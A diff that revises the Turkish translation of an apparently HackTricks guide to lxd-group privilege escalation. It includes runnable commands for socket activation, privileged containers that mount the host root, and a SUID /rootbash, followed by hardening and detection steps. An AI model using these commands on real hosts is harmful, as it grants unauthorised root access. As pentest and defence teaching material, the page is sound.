@@ -1,14 +1,14 @@
-# lxd/lxc Group - Yetki yükseltme
+# <span class="translation-source-anchor" id="lxdlxc-group---privilege-escalation"></span>lxd/lxc Grubu - Yetki yükseltme
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-Host'un LXD yönetim grubuna (genellikle _**lxd**_) üye olmak, daemon üzerinde tam denetim sağlayarak root erişimine giden bir yol sunabilir.<sup>[[1]](#references)</sup> Bu, [runtime control sockets](../../containers-namespaces/container-security/runtime-api-and-daemon-exposure.md) ve [writable host mounts](../../containers-namespaces/container-security/sensitive-host-mounts.md) için açıklanan aynı güven sınırı problemidir: Mevcut süreç zaten bir container içinde olmasa bile yönetim API'sine erişim yeterli olabilir.<sup>[[1]](#references)</sup>
+Ana makinenin LXD yönetim grubuna (genellikle _**lxd**_) üyelik, arka plan hizmetinin tam denetimini sağlayarak root yetkisine giden bir yol sunabilir.<sup>[[1]](#references)</sup> Bu, şu konularda açıklanan aynı güven sınırı sorunudur: [çalışma zamanı denetim soketleri](../../containers-namespaces/container-security/runtime-api-and-daemon-exposure.md) ve [yazılabilir ana makine bağlama noktaları](../../containers-namespaces/container-security/sensitive-host-mounts.md): geçerli işlem henüz bir kapsayıcının içinde olmasa bile yönetim API'sine erişim yeterli olabilir.<sup>[[1]](#references)</sup>
 
-## Ubuntu `lxd-installer` socket aktivasyonu
+## <span class="translation-source-anchor" id="ubuntu-lxd-installer-socket-activation"></span>Ubuntu `lxd-installer` soket etkinleştirmesi
 
-LXD snap'i kurulu değil diye `lxd` üyeliğinin zararsız olduğunu varsaymayın. Ubuntu Server 24.04 ve sonraki sürümlerde, önceden yüklenen `lxd-installer` paketi `/run/lxd-installer.socket` dosyasını `root:lxd` sahibi ve `0660` moduyla sunar. Bir bağlantı, root olarak `lxd-installer@.service` servisini etkinleştirir; bu servis, sudo parolası veya polkit yetkilendirmesi olmadan LXD snap'ini kurar. Bazı wrapper sürümleri, standart girdi bir TTY olmadığında onay istemini de atlar.<sup>[[10]](#references)[[11]](#references)</sup>
+LXD snap'i yüklü değil diye `lxd` üyeliğinin zararsız olduğunu varsaymayın. Ubuntu Server 24.04 ve sonraki sürümlerde, önceden yüklenmiş `lxd-installer` paketi `/run/lxd-installer.socket` dosyasını `root:lxd` sahipliğinde ve `0660` izinleriyle kullanıma sunar. Bir bağlantı, LXD snap'ini sudo parolası veya polkit yetkilendirmesi olmadan yükleyen `lxd-installer@.service` hizmetini root olarak etkinleştirir; bazı sarmalayıcı sürümleri, standart girdi bir TTY olmadığında onay istemini de atlar.<sup>[[10]](#references)[[11]](#references)</sup>
 
-Hesap üyeliğini ve socket ile etkinleştirilen servisi inceleyin:<sup>[[10]](#references)[[11]](#references)</sup>
+Hesap üyeliğini ve soketle etkinleştirilen hizmeti inceleyin:<sup>[[10]](#references)[[11]](#references)</sup>
 
 ```bash
 id -nG
@@ -17,24 +17,24 @@ stat -c '%A %U:%G %n' /run/lxd-installer.socket
 systemctl cat lxd-installer.socket lxd-installer@.service
 ```
 
-Yetkili bir `lxd` grubu testi, yükleyiciyi normal `lxc` sarmalayıcısı üzerinden etkinleştirebilir veya doğrudan sokete bağlanabilir. İkinci yöntem, gerçek yetkilendirme sınırının sarmalayıcı istemi değil, Unix soketi ACL'si olduğunu gösterir:<sup>[[10]](#references)[[11]](#references)</sup>
+`lxd` grubunda yetkili bir kullanıcı, yükleyiciyi normal `lxc` sarmalayıcısı üzerinden veya doğrudan sokete bağlanarak etkinleştirebilir. İkinci yöntem, gerçek yetkilendirme sınırının sarmalayıcı istemi değil Unix soketi ACL'si olduğunu gösterir:<sup>[[10]](#references)[[11]](#references)</sup>
 
 ```bash
 python3 -c 'import socket; s=socket.socket(socket.AF_UNIX); s.connect("/run/lxd-installer.socket"); s.send(b"x"); s.recv(1)'
 lxc version
 ```
 
-Daemon kullanılabilir olduğunda, aşağıdaki ayrıcalıklı container teknikleriyle devam edin.<sup>[[10]](#references)[[11]](#references)</sup>
+Arka plan hizmeti kullanılabilir olduğunda, aşağıdaki ayrıcalıklı kapsayıcı teknikleriyle devam edin.<sup>[[10]](#references)[[11]](#references)</sup>
 
-## İnternet olmadan exploit etme
+## <span class="translation-source-anchor" id="exploiting-without-internet"></span>İnternet olmadan istismar
 
-### Yöntem 1
+### <span class="translation-source-anchor" id="method-1"></span>Yöntem 1
 
-LXD ile kullanmak üzere güvenilir bir depodan Alpine image indirebilirsiniz.
-Canonical'ın LXD image sunucusu günlük derlemeler yayımlar: [https://images.lxd.canonical.com/images/alpine/3.18/amd64/default/](https://images.lxd.canonical.com/images/alpine/3.18/amd64/default/)
+LXD ile kullanmak üzere güvenilir bir depodan Alpine imajı indirebilirsiniz.
+Canonical'ın LXD imaj sunucusu günlük derlemeler yayımlar: [https://images.lxd.canonical.com/images/alpine/3.18/amd64/default/](https://images.lxd.canonical.com/images/alpine/3.18/amd64/default/)
 En yeni derlemeden (dizin adı tarihtir) hem **lxd.tar.xz** hem de **rootfs.squashfs** dosyalarını indirmeniz yeterlidir.<sup>[[8]](#references)</sup>
 
-Alternatif olarak, [proje talimatlarını](https://github.com/lxc/distrobuilder) izleyerek makinenize distrobuilder yükleyebilirsiniz.<sup>[[4]](#references)[[5]](#references)[[6]](#references)</sup>
+Alternatif olarak, [proje talimatlarını](https://github.com/lxc/distrobuilder) izleyerek makinenize distrobuilder kurabilirsiniz.<sup>[[4]](#references)[[5]](#references)[[6]](#references)</sup>
 
 ```bash
 # Install requirements
@@ -59,7 +59,7 @@ wget https://raw.githubusercontent.com/lxc/lxc-ci/master/images/alpine.yaml
 sudo $HOME/go/bin/distrobuilder build-incus alpine.yaml -o image.release=3.18 -o image.architecture=x86_64
 ```
 
-**incus.tar.xz** (**lxd.tar.xz** if you downloaded from the Canonical image server) ve **rootfs.squashfs** dosyalarını yükleyin, ardından imajı içe aktarın ve bir container oluşturun.<sup>[[2]](#references)[[3]](#references)[[5]](#references)[[8]](#references)[[9]](#references)</sup>
+**incus.tar.xz** dosyasını (Canonical imaj sunucusundan indirdiyseniz **lxd.tar.xz** dosyasını) ve **rootfs.squashfs** dosyasını yükleyin, ardından imajı içe aktarın ve bir kapsayıcı oluşturun.<sup>[[2]](#references)[[3]](#references)[[5]](#references)[[8]](#references)[[9]](#references)</sup>
 
 ```bash
 lxc image import lxd.tar.xz rootfs.squashfs --alias alpine
@@ -77,10 +77,10 @@ lxc config device add privesc host-root disk source=/ path=/mnt/root recursive=t
 ```
 
 > [!CAUTION]
-> Bu hatayı bulursanız _**Error: No storage pool found. Please create a new storage pool**_\
-> **`lxd init`** komutunu çalıştırın, varsayılan bir storage pool ayarlayın ve önceki komutları **tekrarlayın**.<sup>[[2]](#references)</sup>
+> Bu hatayla karşılaşırsanız _**Hata: Depolama havuzu bulunamadı. Lütfen yeni bir depolama havuzu oluşturun**_\
+> **`lxd init`** komutunu çalıştırın, varsayılan bir depolama havuzu kurun, ardından önceki komut grubunu **tekrarlayın** .<sup>[[2]](#references)</sup>
 
-Son olarak container'ı başlatın ve host dosya sisteminde root shell açın:<sup>[[1]](#references)[[2]](#references)</sup>
+Son olarak, kapsayıcıyı başlatın ve ana makinenin dosya sisteminde root kabuğu açın:<sup>[[1]](#references)[[2]](#references)</sup>
 
 ```bash
 lxc start privesc
@@ -88,7 +88,7 @@ lxc exec privesc /bin/sh
 [email protected]:~# cd /mnt/root #Here is where the filesystem is mounted
 ```
 
-Bu ayrıcalıklı instance içindeki UID 0 yeniden eşlenmediği için, mount edilmiş host root üzerinden host'a ait bir SUID payload oluşturabilir. Böylece operatörü container shell'inde bırakmak yerine container'dan host'a geçiş tamamlanır:<sup>[[10]](#references)[[11]](#references)</sup>
+Bu ayrıcalıklı örnekte UID 0 yeniden eşlenmediğinden, bağlanmış ana makine kök dizini üzerinden ana makineye ait SUID yükü oluşturabilir. Böylece operatörün kapsayıcı kabuğunda kalması yerine kapsayıcıdan ana makineye geçiş tamamlanır:<sup>[[10]](#references)[[11]](#references)</sup>
 
 ```bash
 # From the host, write the payload through the privileged container
@@ -99,11 +99,11 @@ lxc exec privesc -- /bin/sh -c 'cp /mnt/root/bin/bash /mnt/root/rootbash && chmo
 id
 ```
 
-Payload’ı SUID’i destekleyen bir dosya sistemine yerleştirin. Ayrı bir `/tmp` genellikle `nosuid` olarak mount edilir ve host `/` dizininin recursive olmayan bir bind mount’u altında görünmeyebilir. Bu nedenle host root dosya sistemindeki `/rootbash` gibi bir yol, bu kanıt için daha güvenilirdir.<sup>[[10]](#references)[[11]](#references)</sup>
+Yükü SUID özelliğini destekleyen bir dosya sistemine yerleştirin. Ayrı bir `/tmp` genellikle `nosuid` seçeneğiyle bağlanır ve ana makinenin `/` dizininin özyinelemesiz bağlaması altında görünmeyebilir; bu nedenle bu kanıt için ana makinenin kök dosya sistemindeki `/rootbash` gibi bir yol daha güvenilirdir.<sup>[[10]](#references)[[11]](#references)</sup>
 
-### Yöntem 2
+### <span class="translation-source-anchor" id="method-2"></span>Yöntem 2
 
-Bir Alpine imajı oluşturun ve `security.privileged=true` flag’iyle başlatın. Bu, container root’unu host root’a eşler; ardından `/` dizinini mount etmek host dosya sistemini container içinde görünür hâle getirir.<sup>[[1]](#references)[[7]](#references)[[9]](#references)</sup>
+Bir Alpine imajı oluşturup `security.privileged=true` bayrağıyla başlatın; bu, kapsayıcıdaki root'u ana makinedeki root'a eşler. Ardından `/` dizinini bağlamak, ana makinenin dosya sistemini kapsayıcı içinden erişilebilir kılar.<sup>[[1]](#references)[[7]](#references)[[9]](#references)</sup>
 
 ```bash
 # build a simple alpine image
@@ -125,9 +125,9 @@ lxc init myimage mycontainer -c security.privileged=true
 lxc config device add mycontainer mydevice disk source=/ path=/mnt/root recursive=true
 ```
 
-## Ana Bilgisayar Genelinde AppArmor Yan Etkisi
+## <span class="translation-source-anchor" id="host-wide-apparmor-side-effect"></span>Ana makine genelinde AppArmor yan etkisi
 
-LXD snap'ini başlatmak `/run/sysctl.d/zz-lxd.conf` dosyasını da yazabilir ve hem `kernel.apparmor_restrict_unprivileged_userns` hem de `kernel.apparmor_restrict_unprivileged_unconfined` değerlerini `0` olarak ayarlayabilir. Bu, Ubuntu'nun ayrıcalıksız kullanıcı ad alanlarına yönelik kısıtlamalarını tüm yerel kullanıcılar için zayıflatır. Bu nedenle ana bilgisayarı değerlendirirken LXD'yi etkinleştirmeden önceki ve sonraki değerleri kaydedin.<sup>[[10]](#references)[[11]](#references)</sup>
+LXD snap’ini başlatmak ayrıca `/run/sysctl.d/zz-lxd.conf` dosyasına yazabilir ve hem `kernel.apparmor_restrict_unprivileged_userns` hem de `kernel.apparmor_restrict_unprivileged_unconfined` değerini `0` olarak ayarlayabilir. Bu, Ubuntu’nun ayrıcalıksız kullanıcı ad alanlarına yönelik kısıtlamalarını tüm yerel kullanıcılar için zayıflatır. Bu nedenle ana makineyi değerlendirirken LXD’yi etkinleştirmeden önceki ve sonraki değerleri kaydedin.<sup>[[10]](#references)[[11]](#references)</sup>
 
 ```bash
 cat /run/sysctl.d/zz-lxd.conf 2>/dev/null
@@ -135,9 +135,9 @@ sysctl kernel.apparmor_restrict_unprivileged_userns \
        kernel.apparmor_restrict_unprivileged_unconfined
 ```
 
-## Denetim ve sıkılaştırma
+## <span class="translation-source-anchor" id="audit-and-hardening"></span>Denetim ve sağlamlaştırma
 
-`lxd` üyeliğini root yetkisi verilmesi olarak değerlendirin. Gereksiz bir üyeyi kaldırmak, yalnızca yeni giriş oturumlarında etkili olur; `lxd-installer` paketini kaldırmak veya soketini maskeylemek yalnızca isteğe bağlı kurulum yolunu ortadan kaldırır ve kurulu bir LXD daemon'una zaten erişebilen bir kullanıcının yetkilerini **kısıtlamaz**.<sup>[[10]](#references)[[11]](#references)</sup>
+`lxd` üyeliğini root yetkisi verilmiş gibi değerlendirin. Gereksiz bir üyeyi kaldırmak, yeni oturum açma oturumlarında etkili olur; `lxd-installer` paketini kaldırmak veya soketini maskelemek yalnızca isteğe bağlı kurulum yolunu devre dışı bırakır ve kurulu bir LXD arka plan yordamına zaten erişebilen bir kullanıcıyı **kısıtlamaz** .<sup>[[10]](#references)[[11]](#references)</sup>
 
 ```bash
 getent group lxd
@@ -148,7 +148,7 @@ sudo systemctl mask --now lxd-installer.socket
 # or: sudo apt purge lxd-installer
 ```
 
-Yararlı ihlal göstergeleri arasında `security.privileged=true` olan LXD örnekleri, `source` değeri `/` olan disk aygıtları, `/run/lxd-installer.socket` dosyasına beklenmeyen bağlantılar, yeni SUID dosyaları ve yukarıdaki AppArmor sysctl değerlerinin `1`'den `0`'a geçişi bulunur.<sup>[[10]](#references)[[11]](#references)</sup>
+Ele geçirilme göstergeleri arasında `security.privileged=true` değerine sahip LXD örnekleri, `source` değeri `/` olan disk aygıtları, beklenmeyen `/run/lxd-installer.socket` bağlantıları, yeni SUID dosyaları ve yukarıdaki AppArmor sysctl değerlerinin `1`’den `0`’a geçmesi bulunur.<sup>[[10]](#references)[[11]](#references)</sup>
 
 ```bash
 lxc list
@@ -158,16 +158,16 @@ find / -xdev -type f -perm -4000 2>/dev/null
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [LXD için güvenlik nasıl güçlendirilir](https://canonical.com/lxd/docs/latest/howto/security_harden/)
-- [2] [LXD container'ları ve sanal makineler](https://ubuntu.com/server/docs/how-to/virtualisation/lxd/)
-- [3] [Image'lar nasıl kopyalanır ve içe aktarılır](https://canonical.com/lxd/docs/latest/howto/images_copy/)
+- [1] [LXD güvenliği nasıl sağlamlaştırılır](https://canonical.com/lxd/docs/latest/howto/security_harden/)
+- [2] [LXD kapsayıcıları ve sanal makineler](https://ubuntu.com/server/docs/how-to/virtualisation/lxd/)
+- [3] [Görüntüleri kopyalama ve içe aktarma](https://canonical.com/lxd/docs/latest/howto/images_copy/)
 - [4] [distrobuilder](https://github.com/lxc/distrobuilder)
-- [5] [distrobuilder ile image'lar nasıl derlenir](https://github.com/lxc/distrobuilder/blob/main/doc/howto/build.md)
-- [6] [Alpine image tanımı](https://raw.githubusercontent.com/lxc/lxc-ci/master/images/alpine.yaml)
+- [5] [distrobuilder ile görüntüler nasıl oluşturulur](https://github.com/lxc/distrobuilder/blob/main/doc/howto/build.md)
+- [6] [Alpine görüntü tanımı](https://raw.githubusercontent.com/lxc/lxc-ci/master/images/alpine.yaml)
 - [7] [lxd-alpine-builder derleme betiği](https://raw.githubusercontent.com/saghul/lxd-alpine-builder/master/build-alpine)
-- [8] [LXD image sunucusu](https://images.lxd.canonical.com/)
+- [8] [LXD görüntü sunucusu](https://images.lxd.canonical.com/)
 - [9] [Tür: disk](https://canonical.com/lxd/docs/latest/reference/devices_disk/)
-- [10] [STAR Labs LXD group ayrıcalık yükseltme raporu ve PoC](https://github.com/star-sg/lxd-group-privesc-report)
-- [11] [Eski şarap yeni şişede: On yıllık LXD group root erişimi yeniden silahlandırıldı](https://starlabs.sg/blog/2026/06-old-wine-in-a-new-bottle-a-decade-old-lxd-group-root-re-armed)
+- [10] [STAR Labs LXD grubu ayrıcalık yükseltme raporu ve kavram kanıtı](https://github.com/star-sg/lxd-group-privesc-report)
+- [11] [Yeni şişede eski şarap: On yıllık LXD grubu root erişimi yeniden etkinleştirildi](https://starlabs.sg/blog/2026/06-old-wine-in-a-new-bottle-a-decade-old-lxd-group-root-re-armed)
 
 {{#include ../../../banners/hacktricks-training.md}}
